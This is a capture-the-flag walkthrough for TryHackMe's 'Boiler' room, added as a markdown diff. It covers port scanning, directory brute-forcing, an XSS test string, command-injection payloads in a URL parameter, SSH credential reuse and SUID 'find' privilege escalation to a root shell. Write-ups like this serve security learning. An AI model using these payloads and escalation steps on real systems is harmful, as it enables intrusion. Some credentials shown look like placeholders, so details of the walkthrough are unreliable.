@@ -1,0 +1,212 @@
+#  BOILER CTF — TryHackMe
+
+## Introduction
+
+This walkthrough covers the **Boiler CTF** room on TryHackMe. It's a medium-level CTF box involving **web exploitation**, **command injection**, **SSH lateral movement**, and **privilege escalation** using **SUID binaries**.
+
+## Initial Enumeration — Nmap
+
+Start by scanning the target for open ports and services.
+nmap -sC -sV -p- -O -T4 10.10.X.X
+
+### Flags used:
+
+* `-sC`: Default NSE scripts
+* `-sV`: Version detection
+* `-p-`: Scan all 65535 ports
+* `-O`: OS detection
+* `-T4`: Faster execution
+
+### Sample Nmap Output:
+PORT      STATE SERVICE  VERSION
+21/tcp    open  ftp      vsftpd 3.0.3
+80/tcp    open  http     Apache httpd 2.4.29
+10000/tcp open  http     MiniServ 1.910 (Webmin)
+55007/tcp open  ssh      OpenSSH 7.6p1 Ubuntu
+
+## FTP Exploration
+
+Login via FTP (port 21) with anonymous access:
+ftp 10.10.X.X
+Username: anonymous
+Password: (leave blank)
+
+Switch to root directory:
+cd /
+ls -la
+
+Found a hidden file:
+get .info.txt
+
+### `.info.txt` Analysis:
+
+Try decoding it:
+cat .info.txt | base64 -d
+
+* Contents are encoded, but don’t reveal credentials.
+* Just a tip for deeper enumeration.
+
+## Web Application Enumeration
+
+Visit the main site:
+http://10.10.X.X
+
+Then run a directory brute-force using `gobuster`:
+gobuster dir -u http://10.10.X.X -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,txt,html -t 40
+
+### Discovered Directories:
+
+* `/robots.txt`
+* `/manual`
+* `/joomla`
+* `/joomla/_files`
+* `/joomla/_test`
+* `/joomla/_database`
+* `/joomla/administrator`
+* `/tmp`
+* `/.ssh`
+
+### `robots.txt`:
+
+User-agent: *
+Disallow: /
+Disallow: /tmp
+Disallow: /.ssh
+Disallow: /yellow
+Disallow: /not
+Disallow: /a+rabbit
+Disallow: /hole
+Disallow: /or
+Disallow: /is
+Disallow: /it
+
+ Looks like a riddle — possibly a **red herring**.
+
+### Joomla CMS:
+
+Visit:
+http://10.10.X.X/joomla
+
+* Basic page.
+* Admin panel at `/joomla/administrator`
+
+No default creds worked.
+
+## Hidden Directory Analysis
+
+### `/joomla/_files` and `/joomla/_database`
+
+* Contain base64-like or obfuscated data.
+* Decoding results in gibberish — likely distraction.
+
+### `/joomla/_test`
+
+Accessing:
+http://10.10.X.X/joomla/_test?plot=your_name
+
+* Input is reflected in response.
+* Indicates **Reflected XSS**.
+
+Test:
+http://10.10.X.X/joomla/_test?plot=<script>alert('xss')</script>
+
+ XSS confirmed.
+
+## Command Injection & SSH Access
+
+Try this payload:
+http://10.10.X.X/joomla/_test?plot=;ls
+
+Eventually:
+http://10.10.X.X/joomla/_test?plot=;cat /var/www/html/joomla/_files/log.txt
+
+### Contents of `log.txt`:
+Username: user
+Password: password123
+
+### SSH Access
+ssh user@10.10.X.X -p 55007
+
+Password: `password123`
+
+### Inside `/home/user`:
+
+Check for files:
+ls -la
+
+Found:
+backup.sh
+
+cat backup.sh
+
+Reveals another credential:
+stoner : superduperp@$$no1knows
+
+## Switch User via SSH
+ssh stoner@10.10.X.X -p 55007
+
+Password:
+superduperp@$$no1knows
+
+Now in `stoner`'s home:
+ls -la
+cat ~/.secret
+
+ **User flag acquired!**
+
+
+## Privilege Escalation
+
+### Check Sudo Permissions:
+sudo -l
+
+Output:
+(ALL) NOPASSWD: /usr/bin/messingwithya
+
+Check if the binary exists:
+which messingwithya
+
+ Not found — **red herring**.
+
+
+### Check for SUID Binaries:
+find / -perm -4000 2>/dev/null
+
+Found:
+/usr/bin/find
+
+Refer to GTFOBins: [https://gtfobins.github.io/gtfobins/find/](https://gtfobins.github.io/gtfobins/find/)
+
+### Exploit:
+/usr/bin/find . -exec /bin/sh -p \; -quit
+
+ You are now **root**!
+
+### Grab the Root Flag:
+cd /root
+ls
+cat root.txt
+
+**Root flag captured!**
+
+
+## Notes & Tips
+
+* `joomla/_test` was the main vulnerability.
+* Didn’t exploit Webmin (port 10000).
+* No need to brute-force Joomla admin.
+* `messingwithya` sudo binary didn’t exist — troll.
+* SUID on `find` enabled privilege escalation.
+
+
+## TL;DR Summary
+
+| Phase            | Tool / Method                          | Outcome                        |
+| ---------------- | -------------------------------------- | ------------------------------ |
+| Enumeration      | Nmap, Gobuster                         | Found FTP, Joomla, Webmin, SSH |
+| FTP              | Anonymous login                        | Found `.info.txt` (useless)    |
+| Web              | XSS, Command Injection                 | Found user creds in `log.txt`  |
+| SSH              | Port 55007                             | Gained access with creds       |
+| Lateral Movement | Found `backup.sh` → stoner credentials | Switched to `stoner` user      |
+| Priv Escalation  | `/usr/bin/find` via GTFOBins           | Got root shell                 |
+| Flags            | `.secret`, `root.txt`                  | ✔ User + root owned            |
